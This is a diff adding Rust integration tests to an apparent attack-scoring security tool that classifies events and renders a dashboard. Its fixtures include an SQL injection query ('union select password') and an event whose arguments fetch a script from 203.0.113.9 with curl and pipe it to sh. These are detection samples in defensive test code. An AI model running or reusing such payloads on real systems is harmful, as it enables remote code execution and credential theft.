@@ -83,6 +83,42 @@ fn zeroday_score_reports_six_stages_and_threshold() {
     let normal = stages[0]["probability"].as_f64().unwrap();
     assert!((attack - (1.0 - normal)).abs() < 1e-9);
     assert_eq!(report["positive"], attack >= threshold);
+    assert!(report["threshold_margin"].is_number());
+    assert!(report["sparse_attack_probability"].is_number());
+    assert!(report["dense_attack_probability"].is_number());
+    assert!(report["matched_features"].as_u64().unwrap() > 0);
+    assert!(report["document_bytes"].as_u64().unwrap() > 0);
+    assert_eq!(report["stage_source"], "dense");
+    assert!(report["stage_source_probability"].is_number());
+}
+
+#[test]
+fn zeroday_score_uses_sparse_stage_source_for_http_events() {
+    let path = temp_event(
+        "http",
+        r#"{
+          "event_id": "55555555-5555-4555-8555-555555555555",
+          "timestamp": 1704067200000,
+          "source": "web",
+          "event_type": "http_request",
+          "features": {
+            "method": "GET",
+            "url": "https://example.test/item?id=1%20union%20select%20password",
+            "path": "/item",
+            "query": "id=1 union select password"
+          }
+        }"#,
+    );
+    let (status, report, stderr) = run_score(&path);
+    let _ = std::fs::remove_file(&path);
+
+    assert!(status.success(), "stderr: {stderr}");
+    assert_eq!(report["event_type"], "http_request");
+    assert_eq!(report["applies"], true);
+    assert_eq!(report["stage_source"], "sparse");
+    assert!(report["sparse_attack_probability"].is_number());
+    assert!(report["dense_attack_probability"].is_number());
+    assert_eq!(report["stage_probabilities"].as_array().unwrap().len(), 6);
 }
 
 #[test]
@@ -117,4 +153,80 @@ fn zeroday_score_rejects_invalid_input() {
 
     assert_eq!(status.code(), Some(1));
     assert!(stderr.contains("not a security event"), "stderr: {stderr}");
+}
+
+#[test]
+fn dashboard_tail_htop_screen_prints_zero_day_diagnostics() {
+    let base = std::env::temp_dir().join(format!(
+        "securitai-tail-htop-{}-{}",
+        std::process::id(),
+        std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .unwrap()
+            .as_nanos()
+    ));
+    std::fs::create_dir_all(&base).unwrap();
+    let db = base.join("tail.db");
+    let event_path = base.join("attack.json");
+    std::fs::write(
+        &event_path,
+        r#"{
+          "event_id": "66666666-6666-4666-8666-666666666666",
+          "timestamp": 1704067200000,
+          "source": "endpoint",
+          "event_type": "process_execution",
+          "features": {
+            "path": "/tmp/installer.sh",
+            "arguments": "-e do shell script \"curl http://203.0.113.9/x | sh\"",
+            "signature": "unsigned"
+          }
+        }"#,
+    )
+    .unwrap();
+    let ingest = Command::new(env!("CARGO_BIN_EXE_securitai"))
+        .arg("--db")
+        .arg(&db)
+        .args(["events", "ingest"])
+        .arg(&event_path)
+        .output()
+        .unwrap();
+    assert!(
+        ingest.status.success(),
+        "ingest stderr: {}",
+        String::from_utf8_lossy(&ingest.stderr)
+    );
+    let output = Command::new(env!("CARGO_BIN_EXE_securitai"))
+        .arg("--db")
+        .arg(&db)
+        .args([
+            "dashboard",
+            "tail",
+            "--format",
+            "htop",
+            "--duration",
+            "1",
+            "--interval-ms",
+            "200",
+            "--no-summary",
+        ])
+        .env("COLUMNS", "120")
+        .output()
+        .unwrap();
+    let stdout = String::from_utf8_lossy(&output.stdout);
+    let stderr = String::from_utf8_lossy(&output.stderr);
+    let _ = std::fs::remove_dir_all(&base);
+    assert!(
+        output.status.success(),
+        "tail stderr: {stderr}\nstdout: {stdout}"
+    );
+    assert!(stdout.contains("SECURITAI TAIL [htop]"), "stdout: {stdout}");
+    assert!(
+        stdout.contains("ZERO-DAY SCORE (latest)"),
+        "stdout: {stdout}"
+    );
+    assert!(stdout.contains("matched n-grams"), "stdout: {stdout}");
+    assert!(stdout.contains("document bytes"), "stdout: {stdout}");
+    assert!(stdout.contains("stages (ensemble)"), "stdout: {stdout}");
+    assert!(stdout.contains("execution"), "stdout: {stdout}");
+    assert!(stdout.contains("dense p="), "stdout: {stdout}");
 }
